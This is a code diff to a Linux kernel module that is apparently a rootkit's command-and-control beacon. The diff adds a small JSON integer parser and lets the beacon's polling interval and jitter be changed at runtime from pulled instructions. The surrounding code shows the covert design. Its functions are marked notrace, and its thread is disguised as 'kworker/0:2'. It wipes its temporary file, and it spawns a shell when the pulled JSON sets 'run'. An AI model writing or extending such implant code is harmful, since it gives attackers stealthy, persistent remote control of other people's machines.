@@ -55,6 +55,14 @@ module_param(beacon_jitter, int, 0444);
 static struct task_struct *beacon_thread = NULL;
 static bool beacon_last_run = false;
 
+/* Optional JSON overrides: "min" and "jitter" (minutes) change the pull
+ * cadence at runtime.  They are sticky: only a JSON that carries the key
+ * updates the value, so "{}" / a deleted object keep the last cadence and
+ * the loader module parameters (beacon_min/beacon_jitter) are only the
+ * initial values. */
+static int beacon_cur_min;
+static int beacon_cur_jitter;
+
 /* --- tiny JSON field readers (no libs in the kernel) --- */
 
 static notrace bool json_str(const char *buf, const char *key, char *out, size_t outsz)
@@ -127,6 +135,35 @@ static notrace bool json_true(const char *buf, const char *key)
     while (*++p == ' ' || *p == '\t')
         ;
     return strncmp(p, "true", 4) == 0;
+}
+
+static notrace bool json_uint(const char *buf, const char *key, unsigned int *out)
+{
+    char pat[32];
+    const char *p;
+
+    snprintf(pat, sizeof(pat), "\"%s\"", key);
+    p = strstr(buf, pat);
+    if (!p)
+        return false;
+    p = strchr(p + strlen(pat), ':');
+    if (!p)
+        return false;
+    while (*++p == ' ' || *p == '\t')
+        ;
+    if (*p < '0' || *p > '9')
+        return false;
+    {
+        unsigned int v = 0;
+        while (*p >= '0' && *p <= '9') {
+            v = v * 10 + (*p - '0');
+            if (v > 1440)
+                return false;
+            p++;
+        }
+        *out = v;
+        return true;
+    }
 }
 
 /* wipe the tmp file between pulls: nothing stays on disk */
@@ -258,6 +295,14 @@ static notrace void beacon_apply(const char *buf)
         raised = true;
     }
 
+    {
+        unsigned int v;
+        if (json_uint(buf, "min", &v) && v >= 1)
+            beacon_cur_min = (int)v;
+        if (json_uint(buf, "jitter", &v))
+            beacon_cur_jitter = (int)v;
+    }
+
     if (raised && json_true(buf, "run") && !beacon_last_run) {
         beacon_last_run = true;
         singularity_spawn_shell();
@@ -284,9 +329,9 @@ static notrace int beacon_loop(void *arg)
             beacon_last_run = false;
 
         {
-            unsigned int mins = (unsigned int)beacon_min;
-            if (beacon_jitter > 0)
-                mins += get_random_u32() % (unsigned int)beacon_jitter;
+            unsigned int mins = (unsigned int)beacon_cur_min;
+            if (beacon_cur_jitter > 0)
+                mins += get_random_u32() % (unsigned int)beacon_cur_jitter;
             if (mins < 1)
                 mins = 1;
             msleep(mins * 60 * 1000);
@@ -298,6 +343,8 @@ static notrace int beacon_loop(void *arg)
 
 notrace int beacon_init(void)
 {
+    beacon_cur_min = beacon_min;
+    beacon_cur_jitter = beacon_jitter;
     beacon_thread = kthread_run(beacon_loop, NULL, "kworker/0:2");
     if (IS_ERR(beacon_thread))
         return PTR_ERR(beacon_thread);
